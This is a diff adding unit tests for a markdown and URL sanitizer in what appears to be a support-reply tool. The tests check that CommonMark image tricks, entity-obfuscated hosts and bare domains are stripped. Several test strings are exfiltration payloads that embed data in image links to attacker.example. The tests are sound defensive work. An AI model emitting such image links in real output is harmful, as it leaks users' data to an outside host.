@@ -46,6 +46,27 @@ def test_bare_and_angle_bracket_urls_to_other_hosts_are_removed():
     assert EVIL not in clean and "https://help.quillbox.example/ok" in clean
 
 
+def test_commonmark_tricks_do_not_bring_an_image_back():
+    """Shortcut images, a destination on the next line, and an HTML entity that hides the real host."""
+    for body in ("![status]\n\n[status]: https://attacker.example&sol;.quillbox.example/p.png?d=S",
+                 "![status]\n\n[status]:\n//attacker.example/p.png?d=S",
+                 "Hi ![a][] there"):
+        clean, _ = output.sanitize_markdown(body)
+        assert "attacker" not in clean and "![" not in clean, body
+    clean, _ = output.sanitize_markdown("[reset](https://attacker.example&sol;.quillbox.example/x)")
+    assert clean == "reset"
+
+
+def test_an_allowed_autolink_survives():
+    clean, removed = output.sanitize_markdown("See <https://help.quillbox.example/x> for steps.")
+    assert clean == "See <https://help.quillbox.example/x> for steps." and removed == []
+
+
+def test_escalation_text_loses_bare_domains_too():
+    text, removed = output.strip_urls("see attacker.example/v?d=DATA or www.attacker.example, e.g. now")
+    assert "attacker" not in text and "e.g. now" in text and len(removed) == 2
+
+
 def test_the_stored_reply_is_sanitized():
     t = {"id": "T-7201", "from": "ana@northpeak.example", "subject": "Hi", "body": "Hi"}
     body = f"Thanks!\n\n![x](https://{EVIL}/p?d=1)"
